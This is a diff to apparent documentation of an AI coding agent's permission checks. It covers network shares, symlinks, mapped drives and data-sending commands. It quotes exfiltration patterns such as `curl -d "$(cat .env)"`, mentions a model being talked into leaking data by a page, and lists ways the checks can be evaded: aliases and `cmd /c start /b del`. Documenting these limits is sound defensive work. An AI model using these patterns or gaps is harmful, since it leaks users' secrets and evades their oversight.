@@ -70,6 +70,8 @@ or settings before it pushes, it asks each time.
 
 **Another computer.** On Windows a mere look at `\\server\share`, `//server/share` or `file://server/...` signs in there as the user. So a
 command with such a name in it asks, whatever it does, and Arbor doesn't look there before the yes, nor follow a link that leads there.
+Links are read one by one, from the drive on, and what they say is judged first: also one that leads to another link, one that a pattern
+finds, and `link/..`, which Bash takes from where the link leads.
 Only the session's own folder is free, when it is on such a computer itself. A name that a program puts together as it runs isn't seen.
 
 **What goes out** asks also when it isn't a file by its name but what another command of the line read: `curl -d "$(cat .env)" ...`,
@@ -101,6 +103,10 @@ the system's folders and the session's own folder are never deleted.
 - **`web_fetch` asks nothing for an address outside of the user's network, in Plan mode either.** An address can carry something along
   (`https://.../?a=...`), so a model that was talked into it by a page or a file could send out what it has read that way. The same holds
   for a command that only gets something: `curl "https://.../$(...)"`.
+- **A command that goes through a folder may look at where the links in it lead, on another computer, too:** `ls -la`, `rg word`, `grep -r`,
+  `cp -r`. Arbor's own search and patterns don't. The same holds for git, when a folder's `.git` stands on another computer.
+- A drive letter that stands for a share (`Z:`) is taken for a drive of this computer: the user connected it, and is signed in there. Outside
+  the session's folder it asks as any folder does.
 - A program that opens files by itself (`node script.js`) can change what it likes. So can an MCP server.
 - Bypass stops mistakes, not a model that hides what it does. Not seen: a new alias (`Set-Alias r Remove-Item; r a`), a program's name out
   of a variable that wasn't given in the same line, `cmd /c start /b del a`, a file that `awk`, `perl` or `php` code names
